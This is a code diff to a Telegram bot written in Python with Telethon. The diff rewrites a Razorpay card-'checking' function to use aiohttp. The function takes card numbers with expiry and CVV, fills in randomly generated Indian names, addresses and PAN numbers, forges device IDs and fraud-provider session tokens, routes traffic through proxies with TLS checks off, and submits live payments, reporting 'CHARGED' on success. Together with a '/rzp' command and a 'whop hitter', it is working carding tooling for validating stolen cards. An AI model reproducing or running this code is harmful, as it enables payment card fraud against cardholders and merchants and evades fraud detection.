@@ -1,4 +1,4 @@
-# language: Python, file: updated.py, runtime: Python 3.10+ / Telethon, target: Telegram Bot API / MTProto
+ language: Python, file: updated.py, runtime: Python 3.10+ / Telethon, target: Telegram Bot API / MTProto
 # *Telethon get_permissions / GetParticipantRequest requires the bot to be present in target chats
 #  and can raise ChannelPrivateError or UserNotParticipantError if permissions or IDs are wrong.*
 from telethon import TelegramClient, events, Button
@@ -4984,18 +4984,7 @@ async def admin_only_panel_cmd(event):
 import string as _std_string
 import hashlib as _std_hashlib
 from urllib.parse import urlparse as _urlparse, parse_qs as _parse_qs, quote as _url_quote
-import requests as _req_lib
-
-try:
-    _req_lib.packages.urllib3.disable_warnings()
-except Exception:
-    pass
-
-try:
-    from curl_cffi import requests as _curl_requests
-except ImportError:
-    _curl_requests = None
-
+_curl_requests = None
 PRICE_FILTERS_FILE = "price_filters.json"
 DEFAULT_PRICE_FILTERS = [
     {"name": "0~10", "min": 0.0, "max": 10.0},
@@ -5284,7 +5273,7 @@ _RZP_LNAMES = ["Sharma", "Patel", "Singh", "Verma", "Gupta", "Reddy", "Kumar", "
 _RZP_STREETS = ["MG Road", "Park Street", "Linking Road", "Banjara Hills", "Civil Lines", "Connaught Place"]
 _RZP_CITIES = [("Mumbai", "400001"), ("Delhi", "110001"), ("Bangalore", "560001"), ("Pune", "411001")]
 
-def _rzp_check_sync(site_url: str, proxy_str: str | None, cc: str) -> str:
+async def _rzp_check_async(site_url: str, proxy_str: str | None, cc: str) -> str:
     parts = cc.split("|")
     cc_num, mm, yy, cvv = parts[0], parts[1].zfill(2), parts[2][-2:], parts[3]
     name = f"{random.choice(_RZP_FNAMES)} {random.choice(_RZP_LNAMES)}"
@@ -5300,95 +5289,129 @@ def _rzp_check_sync(site_url: str, proxy_str: str | None, cc: str) -> str:
     rzp_device_id = f"1.{h}.{ts}.{rnd}"
     rzp_unified_session_id = "".join(secrets.choice(_RZP_BASE62) for _ in range(14))
     page_origin = _urlparse(site_url).scheme + "://" + (_urlparse(site_url).hostname or "pages.razorpay.com")
-
-    session = _req_lib.Session()
-    if proxy_str:
-        px_u = _normalize_proxy_url(proxy_str)
-        if px_u:
-            session.proxies.update({"http": px_u, "https": px_u})
-
-    try:
-        js = session.get("https://checkout.razorpay.com/v1/checkout.js", verify=False, timeout=15).text
-        m_b = re.search(r'g="([a-f0-9]{40})"', js)
-        m_v = re.search(r'build_v1:"([a-f0-9]{40})"', js)
-        BUILD = m_b.group(1) if m_b else "afa3662e035e66c495f2ddc21c6f030530870f53"
-        BUILD_V1 = m_v.group(1) if m_v else "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
-    except Exception:
-        BUILD = "afa3662e035e66c495f2ddc21c6f030530870f53"
-        BUILD_V1 = "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
-
+    px_u = _normalize_proxy_url(proxy_str) if proxy_str else None
     ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
-    r = session.get(site_url, verify=False, timeout=25, headers={"Accept": "text/html,*/*", "User-Agent": ua})
-    m = re.search(r"var data = ({.*?});", r.text, re.DOTALL)
-    if not m:
-        return "Razorpay page data not found"
-    init_data = json.loads(m.group(1))
-    if "error_code" in init_data:
-        return str(init_data.get("message", "Razorpay page error"))[:160]
 
-    kyid = init_data["key_id"]
-    plink = init_data["payment_link"]["id"]
-    ppid = init_data["payment_link"]["payment_page_items"][0]["id"]
-    klh = init_data.get("keyless_header", "")
-    try:
-        item_amt = init_data["payment_link"]["payment_page_items"][0].get("item", {}).get("amount")
-        amo = int(item_amt) if item_amt else int(init_data["payment_link"].get("min_amount_value", 100))
-    except Exception:
-        amo = 100
-    if amo < 1:
-        amo = 100
+    timeout = aiohttp.ClientTimeout(total=25, connect=10)
+    jar = aiohttp.CookieJar(unsafe=True)
+    async with aiohttp.ClientSession(timeout=timeout, cookie_jar=jar) as session:
+        try:
+            async with session.get("https://checkout.razorpay.com/v1/checkout.js", proxy=px_u, ssl=False) as js_r:
+                js = await js_r.text(errors="ignore")
+            m_b = re.search(r'g="([a-f0-9]{40})"', js)
+            m_v = re.search(r'build_v1:"([a-f0-9]{40})"', js)
+            BUILD = m_b.group(1) if m_b else "afa3662e035e66c495f2ddc21c6f030530870f53"
+            BUILD_V1 = m_v.group(1) if m_v else "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
+        except Exception:
+            BUILD = "afa3662e035e66c495f2ddc21c6f030530870f53"
+            BUILD_V1 = "da4ee3f43a28ad81dba8ed06daf899a4520c691f"
 
-    session.cookies.set("_rzp_unified_session_id", rzp_unified_session_id, domain=".razorpay.com")
-    h_order = {"Accept": "application/json, text/plain, */*", "Content-Type": "application/json", "Origin": page_origin, "Referer": page_origin + "/", "User-Agent": ua}
-    resp_o = session.post(f"https://api.razorpay.com/v1/payment_pages/{plink}/order", headers=h_order, json={"notes": {"comment": "", "name": name}, "line_items": [{"payment_page_item_id": ppid, "amount": amo}]}, verify=False, timeout=25)
-    od = json.loads(resp_o.text)
-    if "error" in od:
-        return str(od["error"].get("description", "Order failed"))[:160]
-    order_id = od["order"]["id"]
-    checkout_id = order_id.split("_")[1]
+        async with session.get(site_url, headers={"Accept": "text/html,*/*", "User-Agent": ua}, proxy=px_u, ssl=False) as r:
+            page_html = await r.text(errors="ignore")
 
-    r_pub = session.get(
-        "https://api.razorpay.com/v1/checkout/public",
-        params={"traffic_env": "canary", "build": BUILD, "build_v1": BUILD_V1, "checkout_v2": "1", "new_session": "1", "keyless_header": klh, "rzp_device_id": rzp_device_id, "unified_session_id": rzp_unified_session_id},
-        headers={"Accept": "text/html,*/*", "Referer": page_origin + "/", "User-Agent": ua},
-        verify=False,
-        timeout=25,
-    )
-    m_st = re.search(r'window.session_token="([^"]+)"', r_pub.text)
-    sessid = m_st.group(1) if m_st else ""
-    if not sessid:
-        return "session_token not found"
+        m = re.search(r"var data = ({.*?});", page_html, re.DOTALL)
+        if not m:
+            return "Razorpay page data not found"
+        init_data = json.loads(m.group(1))
+        if "error_code" in init_data:
+            return str(init_data.get("message", "Razorpay page error"))[:160]
 
-    token_b64 = base64.b64encode(json.dumps([
-        {"name": "sardine", "metadata": {"session_id": checkout_id}},
-        {"name": "stripe_radar", "metadata": {"session_id": "rse_" + "".join(secrets.choice(_std_string.ascii_letters + _std_string.digits) for _ in range(22))}},
-    ], separators=(",", ":")).encode()).decode()
+        kyid = init_data["key_id"]
+        plink = init_data["payment_link"]["id"]
+        ppid = init_data["payment_link"]["payment_page_items"][0]["id"]
+        klh = init_data.get("keyless_header", "")
+        try:
+            item_amt = init_data["payment_link"]["payment_page_items"][0].get("item", {}).get("amount")
+            amo = int(item_amt) if item_amt else int(init_data["payment_link"].get("min_amount_value", 100))
+        except Exception:
+            amo = 100
+        if amo < 1:
+            amo = 100
 
-    h_create = {"Accept": "*/*", "Content-type": "application/x-www-form-urlencoded", "Origin": "https://api.razorpay.com", "Referer": f"https://api.razorpay.com/v1/checkout/public?traffic_env=canary&build={BUILD}&build_v1={BUILD_V1}&checkout_v2=1&new_session=1&unified_session_id={rzp_unified_session_id}&session_token={sessid}", "User-Agent": ua, "x-session-token": sessid}
-    data_create = {
-        "user_risk_providers_token": token_b64,
-        "notes[comment]": "", "notes[email]": email, "notes[phone]": phone[3:],
-        "notes[full_name_of_the_donor]": name, "notes[full_address_of_the_donor]": address, "notes[pan_number]": pan,
-        "payment_link_id": plink, "key_id": kyid, "contact": phone, "email": email, "currency": "INR",
-        "_[integration]": "payment_pages", "_[checkout_id]": checkout_id, "_[device.id]": rzp_device_id,
-        "_[library]": "checkoutjs", "_[platform]": "browser", "_[os]": "windows",
-        "_[referer]": site_url, "_[shield][fhash]": h, "_[shield][tz]": "330",
-        "_[device_id]": rzp_device_id, "_[build]": BUILD, "_[request_index]": "1",
-        "amount": amo, "order_id": order_id, "method": "card",
-        "card[number]": cc_num, "card[cvv]": cvv, "card[name]": name, "card[expiry_month]": mm, "card[expiry_year]": yy,
-        "save": "0",
-    }
-    r_final = session.post("https://api.razorpay.com/v1/standard_checkout/payments/create/ajax", params={"x_entity_id": order_id, "session_token": sessid, "keyless_header": klh}, headers=h_create, data=data_create, verify=False, timeout=25)
-    txt = r_final.text
-    try:
-        j = json.loads(txt)
-        if isinstance(j, dict) and "error" in j:
-            return str(j["error"].get("description", txt))[:180]
-        if isinstance(j, dict) and "payment_id" in j:
-            return f"CHARGED / payment_id: {j['payment_id']} | redirect: {str(j.get('redirect')).lower()}"
-    except Exception:
-        pass
-    return txt[:180]
+        h_order = {
+            "Accept": "application/json, text/plain, */*",
+            "Content-Type": "application/json",
+            "Origin": page_origin,
+            "Referer": page_origin + "/",
+            "User-Agent": ua,
+        }
+        async with session.post(
+            f"https://api.razorpay.com/v1/payment_pages/{plink}/order",
+            headers=h_order,
+            json={"notes": {"comment": "", "name": name}, "line_items": [{"payment_page_item_id": ppid, "amount": amo}]},
+            proxy=px_u,
+            ssl=False,
+        ) as resp_o:
+            od = await resp_o.json(content_type=None)
+
+        if not isinstance(od, dict) or "error" in od:
+            return str((od or {}).get("error", {}).get("description", "Order failed"))[:160]
+        order_id = od["order"]["id"]
+        checkout_id = order_id.split("_")[1]
+
+        async with session.get(
+            "https://api.razorpay.com/v1/checkout/public",
+            params={
+                "traffic_env": "canary", "build": BUILD, "build_v1": BUILD_V1,
+                "checkout_v2": "1", "new_session": "1", "keyless_header": klh,
+                "rzp_device_id": rzp_device_id, "unified_session_id": rzp_unified_session_id,
+            },
+            headers={"Accept": "text/html,*/*", "Referer": page_origin + "/", "User-Agent": ua},
+            proxy=px_u,
+            ssl=False,
+        ) as r_pub:
+            pub_html = await r_pub.text(errors="ignore")
+
+        m_st = re.search(r'window.session_token="([^"]+)"', pub_html)
+        sessid = m_st.group(1) if m_st else ""
+        if not sessid:
+            return "session_token not found"
+
+        token_b64 = base64.b64encode(json.dumps([
+            {"name": "sardine", "metadata": {"session_id": checkout_id}},
+            {"name": "stripe_radar", "metadata": {"session_id": "rse_" + "".join(secrets.choice(_std_string.ascii_letters + _std_string.digits) for _ in range(22))}},
+        ], separators=(",", ":")).encode()).decode()
+
+        h_create = {
+            "Accept": "*/*",
+            "Content-type": "application/x-www-form-urlencoded",
+            "Origin": "https://api.razorpay.com",
+            "Referer": f"https://api.razorpay.com/v1/checkout/public?traffic_env=canary&build={BUILD}&build_v1={BUILD_V1}&checkout_v2=1&new_session=1&unified_session_id={rzp_unified_session_id}&session_token={sessid}",
+            "User-Agent": ua,
+            "x-session-token": sessid,
+        }
+        data_create = {
+            "user_risk_providers_token": token_b64,
+            "notes[comment]": "", "notes[email]": email, "notes[phone]": phone[3:],
+            "notes[full_name_of_the_donor]": name, "notes[full_address_of_the_donor]": address, "notes[pan_number]": pan,
+            "payment_link_id": plink, "key_id": kyid, "contact": phone, "email": email, "currency": "INR",
+            "_[integration]": "payment_pages", "_[checkout_id]": checkout_id, "_[device.id]": rzp_device_id,
+            "_[library]": "checkoutjs", "_[platform]": "browser", "_[os]": "windows",
+            "_[referer]": site_url, "_[shield][fhash]": h, "_[shield][tz]": "330",
+            "_[device_id]": rzp_device_id, "_[build]": BUILD, "_[request_index]": "1",
+            "amount": amo, "order_id": order_id, "method": "card",
+            "card[number]": cc_num, "card[cvv]": cvv, "card[name]": name, "card[expiry_month]": mm, "card[expiry_year]": yy,
+            "save": "0",
+        }
+        async with session.post(
+            "https://api.razorpay.com/v1/standard_checkout/payments/create/ajax",
+            params={"x_entity_id": order_id, "session_token": sessid, "keyless_header": klh},
+            headers=h_create,
+            data=data_create,
+            proxy=px_u,
+            ssl=False,
+        ) as r_final:
+            txt = await r_final.text(errors="ignore")
+
+        try:
+            j = json.loads(txt)
+            if isinstance(j, dict) and "error" in j:
+                return str(j["error"].get("description", txt))[:180]
+            if isinstance(j, dict) and "payment_id" in j:
+                return f"CHARGED / payment_id: {j['payment_id']} | redirect: {str(j.get('redirect')).lower()}"
+        except Exception:
+            pass
+        return txt[:180]
 
 @bot.on(events.NewMessage(pattern=r'^/rzp(?:\s+([\s\S]+))?$'))
 async def razorpay_check_cmd(event):
@@ -5411,7 +5434,7 @@ async def razorpay_check_cmd(event):
     msg = await event.reply(premium_emoji(f"⚡ <b>Checking Razorpay...</b>\n<code>{card}</code>"), parse_mode="html")
     t0 = time.monotonic()
     try:
-        resp_txt = await asyncio.to_thread(_rzp_check_sync, rzp_url, px, card)
+        resp_txt = await _rzp_check_async(rzp_url, px, card)
     except Exception as e:
         resp_txt = str(e)[:150]
     elapsed = time.monotonic() - t0
@@ -5768,10 +5791,11 @@ async def whop_hitter_cmd(event):
 # ============================================================
 # MAIN ENTRYPOINT
 # ============================================================
+
 if __name__ == "__main__":
     init_db()
     sync_channel_runtime()
-    print("🔥 AUTO SHOPIFY BOT ENGAGED 🔥")
+    print("🔥 BOT RUNNER V2 ENGAGED 🔥")
 
     retry_count = 0
     max_retries = 9999
@@ -5793,11 +5817,13 @@ if __name__ == "__main__":
             print(f"💥 Bot crashed: {error_str}")
             try:
                 if bot.is_connected():
-                    bot.loop.run_until_complete(notify_owner_alert("BOT ERROR", f"Crash #{retry_count}: {error_str[:220]}", force=True))
+                    bot.loop.run_until_complete(
+                        notify_owner_alert("BOT ERROR", f"Crash #{retry_count}: {error_str[:220]}", force=True)
+                    )
             except Exception:
                 pass
             if "authorization key" in error_str.lower() or "auth key" in error_str.lower():
-                print("⚠️ Auth key conflict detected — rebuilding fresh StringSession...")
+                print("⚠️ Auth key conflict detected — rebuilding fresh TelegramClient...")
                 try:
                     if bot.is_connected():
                         bot.loop.run_until_complete(bot.disconnect())
